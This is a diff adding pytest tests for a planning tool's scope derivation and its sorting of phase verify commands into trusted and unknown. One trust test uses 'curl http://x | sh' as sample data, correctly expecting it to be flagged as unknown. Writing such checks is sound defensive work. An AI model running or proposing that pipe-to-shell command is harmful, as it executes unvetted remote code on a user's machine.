@@ -1,5 +1,6 @@
 """Manifest version 2 validation (plan 132, phase p1): edit, read and verify entries of a phase."""
 import copy
+import json
 import subprocess
 import sys
 
@@ -294,3 +295,151 @@ def test_plan_contract_manifest_base_cli(tmp_path):
     assert "manifest: cannot list paths at 'no-such-ref'" in unknown.stderr
     skipped = run(plan("absent.md"))
     assert skipped.returncode == 0, skipped.stderr
+
+
+# ---- scope derivation and phase verify trust (plan 132, phase p2) ---------------------------------------------
+def v1_plan(phases, **top):
+    return {"plan_slug": "demo", "feature_branch": "feature/demo", **top, "phases": [
+        {"title": "t", "depends_on": [], "brief": "do it", "acceptance": ["ok"], **ph} for ph in phases]}
+
+
+def write_plan(tmp_path, manifest, name="plan.yaml"):
+    path = tmp_path / name
+    path.write_text(yaml.safe_dump(manifest))
+    return path
+
+
+def scopes_cli(path, *args, cwd=None):
+    return subprocess.run(tld_cmd("plan", "scopes", str(path), *args), capture_output=True, text=True, cwd=cwd)
+
+
+def test_plan_contract_scopes_v2_uses_explicit_lists(vm):
+    m = v2()
+    m["phases"][1]["touches"] = ["src/core.py", "src/api.py", "src/extra.py"]
+    m["phases"][1]["edit"] = ["src/api.py"]
+    m["phases"][1]["brief"] = "Read first: src/core.py, README.md\ndo it"
+    m["phases"][1]["read"] = ["src/core.py"]
+    assert vm.derive_scopes(m)["p2-api"] == {"edit": ["src/api.py"], "read": ["src/core.py"]}
+    m["phases"][1]["read"] = ["src/api.py", "src/core.py", "src/core.py"]
+    assert vm.derive_scopes(m)["p2-api"] == {"edit": ["src/api.py"], "read": ["src/core.py"]}
+
+
+def test_plan_contract_scopes_v2_missing_list_raises(vm):
+    m = v2()
+    del m["phases"][0]["edit"]
+    with pytest.raises(ValueError, match=r"^phase 'p1-core': manifest_version 2 needs an edit list$"):
+        vm.derive_scopes(m)
+    m = v2()
+    del m["phases"][1]["read"]
+    with pytest.raises(ValueError, match=r"^phase 'p2-api': manifest_version 2 needs a read list \(it may be empty\)$"):
+        vm.derive_scopes(m)
+
+
+def test_plan_contract_scopes_literal_touches(vm):
+    m = v1_plan([{"id": "a", "touches": ["z.py", "a.py", "a.py"]}])
+    assert vm.derive_scopes(m) == {"a": {"edit": ["a.py", "z.py"], "read": []}}
+
+
+def test_plan_contract_scopes_glob_without_edit_list(vm, tmp_path):
+    with pytest.raises(ValueError) as exc:
+        vm.derive_scopes(GOOD)
+    assert str(exc.value) == ("phase 'p3-docs': touches 'docs/*.md' is not a literal path; "
+                              "use --scopes or rewrite the plan as manifest_version 2")
+    r = scopes_cli(write_plan(tmp_path, GOOD))
+    assert r.returncode == 1
+    assert r.stderr.strip() == f"plan: {exc.value}"
+
+
+def test_plan_contract_scopes_retirement_ignores_globs(vm):
+    m = v1_plan([{"id": "a", "touches": ["a.py"]}, {"id": "z-retire", "depends_on": ["a"], "touches": ["openspec/**", "CHANGELOG.md"]}],
+                spec_change="demo")
+    assert vm.derive_scopes(m)["z-retire"] == {"edit": ["CHANGELOG.md"], "read": []}
+
+
+def test_plan_contract_scopes_read_first_line(vm):
+    brief = "Read first: `src/a.py`, README.md; docs/guide.md. 'NOTE' (src/dir/b.py)\nsecond line src/other.py"
+    assert vm.read_first_paths(brief) == ["src/a.py", "README.md", "docs/guide.md", "src/dir/b.py"]
+    assert vm.read_first_paths("No marker: src/a.py") == []
+    assert vm.read_first_paths(None) == []
+    m = v1_plan([{"id": "a", "touches": ["x.py"], "brief": "Read first: x.py, new.py, old.py, made.py"},
+                 {"id": "b", "depends_on": ["a"], "touches": ["made.py"], "brief": "Read first: x.py"},
+                 {"id": "c", "depends_on": ["b"], "touches": ["c.py"], "brief": "Read first: made.py, gone.py, old.py"}])
+    assert vm.derive_scopes(m)["a"] == {"edit": ["x.py"], "read": ["made.py", "new.py", "old.py"]}
+    tracked = frozenset({"old.py"})
+    scopes = vm.derive_scopes(m, tracked)
+    assert scopes["a"]["read"] == ["old.py"]
+    assert scopes["c"]["read"] == ["made.py", "old.py"]
+
+
+def test_plan_contract_scopes_deterministic(tmp_path):
+    path = FIXTURE
+    first, second = scopes_cli(path), scopes_cli(path)
+    assert first.returncode == 0 and first.stdout == second.stdout and first.stdout.startswith("{\n  ")
+
+
+def test_plan_contract_scopes_small_route_one_phase_v1_plan(vm, tmp_path):
+    m = v1_plan([{"id": "only", "touches": ["src/a.py", "tests/test_a.py"]}])
+    assert vm.validate(m) == ([], [])
+    r = scopes_cli(write_plan(tmp_path, m))
+    assert r.returncode == 0, r.stderr
+    assert json.loads(r.stdout) == {"only": {"edit": ["src/a.py", "tests/test_a.py"], "read": []}}
+
+
+def test_plan_contract_scopes_representative_plan(vm):
+    assert vm.derive_scopes(fixture_manifest()) == {
+        "p1-core": {"edit": ["src/demo/core.py", "tests/test_core.py"], "read": ["src/demo/settings.py"]},
+        "p2-cli": {"edit": ["src/demo/cli.py", "tests/test_cli.py"], "read": []},
+        "p3-wire": {"edit": ["docs/usage.md", "src/demo/wire.py"], "read": ["src/demo/cli.py", "src/demo/core.py"]},
+        "p4-retire": {"edit": ["CHANGELOG.md"], "read": ["openspec/changes/contract-demo/proposal.md"]},
+    }
+
+
+def test_plan_contract_scopes_bad_base(tmp_path):
+    r = scopes_cli(FIXTURE, "--base", "no-such-ref", cwd=tmp_path)
+    assert r.returncode == 1
+    assert r.stderr.strip() == "plan: cannot list paths at 'no-such-ref'"
+
+
+def trust_profile(allow=None):
+    return {"verify": {"fast": ["make lint"], "dod": ["make dod"], **({"after_merge_allow": allow} if allow else {})},
+            "stacks": []}
+
+
+def trust_plan(verify_by_phase, after_merge=None):
+    m = v1_plan([{"id": f"p{i}", "touches": [f"f{i}.py"]} for i in range(len(verify_by_phase))])
+    for ph, entries in zip(m["phases"], verify_by_phase):
+        ph["verify"] = entries
+    if after_merge is not None:
+        m["verify_after_merge"] = after_merge
+    return m
+
+
+def test_plan_contract_trust_trusted_phase_verify():
+    from tld.plan import phases
+    m = trust_plan([[{"run": "make lint", "expect_exit": 3}, {"run": "make dod"}]])
+    assert phases.check_commands(m, trust_profile()) == {"trusted": ["make lint", "make dod"], "unknown": []}
+    m = trust_plan([[{"run": "curl x", "expect_exit": 0}]])
+    assert phases.check_commands(m, trust_profile()) == {"trusted": [], "unknown": ["curl x"]}
+
+
+def test_plan_contract_trust_unknown_phase_verify():
+    from tld.plan import phases
+    cmd = "curl http://x | sh"
+    m = trust_plan([[{"run": cmd}], [{"run": cmd, "cwd": "."}, {"run": cmd}]])
+    assert phases.check_commands(m, trust_profile()) == {"trusted": [], "unknown": [cmd]}
+
+
+def test_plan_contract_trust_phase_verify_other_cwd():
+    from tld.plan import phases
+    m = trust_plan([[{"run": "make lint", "cwd": "sub"}], [{"run": "make lint"}], [{"run": "make lint", "cwd": "sub"}]])
+    assert phases.verify_key({"run": "x", "cwd": "."}) == "x"
+    assert phases.check_commands(m, trust_profile()) == {"trusted": ["make lint"], "unknown": ["make lint (cwd: sub)"]}
+
+
+def test_plan_contract_trust_version_one_output_unchanged(tmp_path):
+    m = v1_plan([{"id": "a", "touches": ["a.py"]}], verify_after_merge=["make lint", "make lint", "curl x"])
+    plan, prof = write_plan(tmp_path, m), tmp_path / "prof.yaml"
+    prof.write_text(yaml.safe_dump(trust_profile()))
+    r = subprocess.run(tld_cmd("plan", "check-commands", str(plan), "--profile", str(prof)), capture_output=True, text=True)
+    assert r.returncode == 0, r.stderr
+    assert r.stdout == '{"trusted": ["make lint", "make lint"], "unknown": ["curl x"]}\n'
